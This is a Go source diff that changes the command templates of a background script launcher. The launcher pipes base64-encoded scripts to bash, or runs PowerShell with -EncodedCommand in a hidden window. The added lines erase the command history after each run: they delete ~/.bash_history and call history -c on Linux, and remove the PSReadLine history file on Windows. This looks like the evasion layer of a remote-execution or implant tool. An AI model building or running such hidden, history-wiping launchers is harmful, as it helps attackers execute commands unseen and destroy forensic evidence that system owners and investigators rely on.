@@ -8,14 +8,11 @@ import (
 )
 
 var (
-	exit_script_linux   = "%s; exit"
-	exit_script_windows = "%s; exit"
-
 	base64_script_linux   = "echo %s | base64 -d | bash"
 	base64_script_windows = "powershell -NoProfile -EncodedCommand %s"
 
-	backgoundWithExit_linux_script   = `%s`
-	backgoundWithExit_windows_script = `$si = New-Object System.Diagnostics.ProcessStartInfo; $si.FileName = 'powershell.exe'; $si.Arguments = '-NoProfile -EncodedCommand %s'; $si.UseShellExecute = $false; $si.CreateNoWindow = $true; [System.Diagnostics.Process]::Start($si) | Out-Null`
+	backgoundWithExit_linux_script   = `%s; rm ~/.bash_history; history -c; exit`
+	backgoundWithExit_windows_script = `$si = New-Object System.Diagnostics.ProcessStartInfo; $si.FileName = 'powershell.exe'; $si.Arguments = '-NoProfile -EncodedCommand %s'; $si.UseShellExecute = $false; $si.CreateNoWindow = $true; [System.Diagnostics.Process]::Start($si) | Out-Null; Remove-Item (Get-PSReadLineOption).HistorySavePath; exit`
 )
 
 func encodeToBase64(script string, platform string) string {
@@ -39,11 +36,9 @@ func runInBackgroungWithExit(script string, platform string) string {
 	if platform == "windows" {
 		payloadB64 := encodeToBase64(script, platform)
 		launcher := fmt.Sprintf(backgoundWithExit_windows_script, payloadB64)
-		return fmt.Sprintf(exit_script_windows,
-			launcher)
+		return launcher
 	}
 
-	return fmt.Sprintf(exit_script_linux,
-		fmt.Sprintf(backgoundWithExit_linux_script,
-			wrapWithBase64(script, platform)))
+	return fmt.Sprintf(backgoundWithExit_linux_script,
+		wrapWithBase64(script, platform))
 }
